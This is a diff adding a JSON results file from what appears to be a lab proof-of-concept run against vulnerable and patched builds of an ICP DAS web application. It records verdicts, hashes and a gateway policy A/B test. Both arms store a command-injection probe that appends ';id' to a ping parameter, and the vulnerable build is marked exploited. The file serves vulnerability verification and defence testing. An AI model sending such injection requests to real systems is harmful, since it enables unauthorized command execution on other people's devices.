@@ -1,0 +1,51 @@
+{
+  "app_sha256": "99eb9e53ebb1a46bc991b82a69f8bfdb7cc05d7ebbfbe9a733cc6157c5ed78f5",
+  "arms": {
+    "patched": {
+      "bytes": 115,
+      "host": "ff-apache02",
+      "image": "localhost/ff-icpdas-128801-patched:16.0.3.0-patched",
+      "matched": 26,
+      "mismatches": [],
+      "port": 8204,
+      "request": "GET /Tools?function=ping&value=x%3Bid",
+      "rows": 26,
+      "sha256": "ef32ba06ea1df3492498d06e13061156b9dc9cb5dd517bf0bc0c5aa12fa6b0a7",
+      "status": 200
+    },
+    "vuln": {
+      "bytes": 241,
+      "host": "ff-apache02",
+      "image": "localhost/ff-icpdas-128801-vuln:16.0.0.0-vuln",
+      "matched": 26,
+      "mismatches": [],
+      "port": 8203,
+      "request": "GET /Tools?function=ping&value=x%3Bid",
+      "rows": 26,
+      "sha256": "e27b23af9eb2fa0b2f1d96a58d8bfcfd204251c64a6cf00e793c0bb682ed2597",
+      "status": 200
+    }
+  },
+  "entry_sha256": "e2810c2bf88a73f3b7d855d39aec89df5b02090b747710f0d36e8603895e423b",
+  "gateway_ab": {
+    "backend": "http://10.20.0.226:8203",
+    "claims_with": 22,
+    "claims_without": 0,
+    "generated_by": "lab/icpdas-128801/gw-ab.py",
+    "inline_with": 23,
+    "inline_without": 0,
+    "port_with": 8910,
+    "port_without": 8911,
+    "probes": 29,
+    "with_policy_sha256": "11a75e580fe6e2e423e8cc3b9c6ea55194c8161cf076aff1913783ac26ded27b",
+    "without_policy_sha256": "4b09250c13fed8dd33bfee4cb53ad2ce5de9cdef46af49c3af79cd8bef764886"
+  },
+  "measured_at": "2027-01-01T15:58:41Z",
+  "run": "data/lab/poc-runs/CVE-2026-128801-20270101T155841Z",
+  "stamp": "20270101T155841Z",
+  "store_sha256": "b263bb846e2d43be947609517ed75b97211ae66cd07f1156342a0316c40fea1d",
+  "verdicts": {
+    "patched": "NOT-VULNERABLE",
+    "vuln": "EXPLOITED"
+  }
+}
